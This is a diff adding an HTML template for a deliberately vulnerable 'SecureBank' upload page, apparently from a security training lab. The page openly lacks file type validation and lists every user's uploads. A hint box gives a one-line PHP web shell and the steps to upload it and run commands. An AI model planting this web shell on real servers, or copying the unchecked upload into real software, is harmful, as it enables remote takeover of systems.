@@ -1,0 +1,75 @@
+<!DOCTYPE html><html lang="en"><head><meta charset="UTF-8"/><title>SecureBank — Upload</title>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=Space+Grotesk:wght@600;700&display=swap" rel="stylesheet"/>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{background:#0b0e1a;color:#e2e8f0;font-family:'Inter',sans-serif;min-height:100vh;padding:40px}
+.container{max-width:700px;margin:0 auto}
+h2{font-family:'Space Grotesk',sans-serif;font-size:1.4rem;margin-bottom:4px}
+.sub{color:#64748b;font-size:.82rem;margin-bottom:28px}
+.upload-box{background:#111827;border:2px dashed #1e2d45;border-radius:12px;padding:32px;text-align:center;margin-bottom:24px;transition:border-color .2s}
+.upload-box:hover{border-color:#3b82f6}
+.upload-box p{color:#64748b;font-size:.85rem}
+input[type=file]{display:none}
+.upload-label{display:inline-block;margin:12px 0;padding:10px 24px;background:#3b82f6;color:#fff;border-radius:8px;cursor:pointer;font-weight:600;font-size:.85rem}
+.rce-hint{background:#0d1a2a;border:1px solid #3b82f633;border-radius:8px;padding:14px;margin-bottom:20px;font-size:.78rem;color:#93c5fd}
+.rce-hint strong{color:#3b82f6;display:block;margin-bottom:6px}
+.rce-hint ol{margin-left:16px;line-height:1.9}
+.btn{width:100%;padding:13px;background:#3b82f6;color:#fff;border:none;border-radius:8px;font-size:.95rem;font-weight:600;cursor:pointer;margin-top:12px}
+.btn:hover{background:#2563eb}
+.success{background:#0d1f1a;border:1px solid #10b98133;border-radius:8px;padding:14px;margin-top:16px;color:#6ee7b7;font-size:.85rem}
+table{width:100%;border-collapse:collapse;background:#111827;border-radius:10px;overflow:hidden;border:1px solid #1e2d45}
+table th,table td{padding:11px 16px;font-size:.82rem;border-bottom:1px solid #1e2d45;text-align:left}
+table th{color:#64748b;font-size:.72rem;text-transform:uppercase;letter-spacing:.06em}
+table tr:last-child td{border:none}
+a{color:#3b82f6;text-decoration:none}
+a:hover{text-decoration:underline}
+.back{margin:20px 0;font-size:.82rem}<a style="color:#3b82f6;text-decoration:none" href="/dashboard">← Dashboard</a>
+</style>
+</head>
+<body>
+<div class="container">
+  <h2>📁 Document Upload</h2>
+  <p class="sub">Upload bank statements or KYC documents — no file type validation (RCE vulnerability)</p>
+
+  <div class="rce-hint">
+    <strong>🔴 FILE UPLOAD RCE — MITRE T1190 (CWE-434)</strong>
+    <ol>
+      <li>Create a file <code>shell.php</code> with content: <code>&lt;?php echo shell_exec($_GET['cmd']); ?&gt;</code></li>
+      <li>Upload it using the form below</li>
+      <li>Access it at <code>/uploads/shell.php?cmd=id</code> for remote code execution</li>
+    </ol>
+  </div>
+
+  <form method="POST" enctype="multipart/form-data">
+    <div class="upload-box">
+      <p>Drop any file here or click to choose</p>
+      <label class="upload-label" for="fileInput">📎 Choose File</label>
+      <input type="file" id="fileInput" name="file" onchange="document.getElementById('fn').textContent=this.files[0]?.name||''"/>
+      <p id="fn" style="color:#10b981;margin-top:8px;font-size:.82rem"></p>
+    </div>
+    <button class="btn" type="submit">Upload Document →</button>
+  </form>
+
+  {% if message %}<div class="success">✅ {{ message }}</div>{% endif %}
+
+  {% if uploads %}
+  <h3 style="margin:28px 0 12px;font-size:.95rem">Uploaded Files (All Users)</h3>
+  <table>
+    <thead><tr><th>#</th><th>Filename</th><th>Uploaded By</th><th>Time</th><th>Access</th></tr></thead>
+    <tbody>
+      {% for u in uploads %}
+      <tr>
+        <td style="color:#64748b">{{ u['id'] }}</td>
+        <td style="font-family:monospace">{{ u['filename'] }}</td>
+        <td>{{ u['uploader'] }}</td>
+        <td style="color:#64748b;font-size:.75rem">{{ u['ts'] }}</td>
+        <td><a href="/uploads/{{ u['filename'] }}" target="_blank">View →</a></td>
+      </tr>
+      {% endfor %}
+    </tbody>
+  </table>
+  {% endif %}
+
+  <div class="back" style="margin-top:20px;font-size:.82rem"><a href="/dashboard">← Dashboard</a></div>
+</div>
+</body></html>
